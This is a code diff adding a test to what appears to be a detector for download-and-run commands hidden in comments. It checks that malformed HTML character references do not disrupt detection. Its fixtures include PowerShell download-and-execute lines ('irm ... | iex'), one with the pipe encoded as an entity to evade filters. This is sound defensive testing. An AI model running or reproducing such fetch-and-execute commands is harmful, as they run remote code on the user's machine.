@@ -7,6 +7,7 @@ import {
   findDownloadAndRun,
   hasWarned,
   isFromStranger,
+  plain,
   warning,
 } from "../lib/comment-guard.mjs";
 
@@ -48,6 +49,15 @@ test("finds the commands that download code and run it", () => {
     "a code block in a comment that also warns": `Don't run this as administrator:\n${lure(`iex (irm ${SPLIT})`)}`,
   };
   for (const [name, body] of Object.entries(hits)) assert.ok(findDownloadAndRun(body), name);
+});
+
+test("invalid numeric character references do not interrupt comment checks", () => {
+  for (const ref of ["&#1114112;", "&#x110000;", `&#${"9".repeat(400)};`, "&#0;", "&#xD800;"]) {
+    assert.equal(plain(ref), "\uFFFD", ref);
+    assert.equal(findDownloadAndRun(`A comment with ${ref}`), null);
+    assert.ok(findDownloadAndRun(`${ref}\nirm https://example.invalid/a &#x7c; iex`));
+  }
+  assert.equal(plain("&#124;&#x10FFFF;"), "|\u{10FFFF}");
 });
 
 test("leaves alone what only mentions, quotes or warns about such commands", () => {
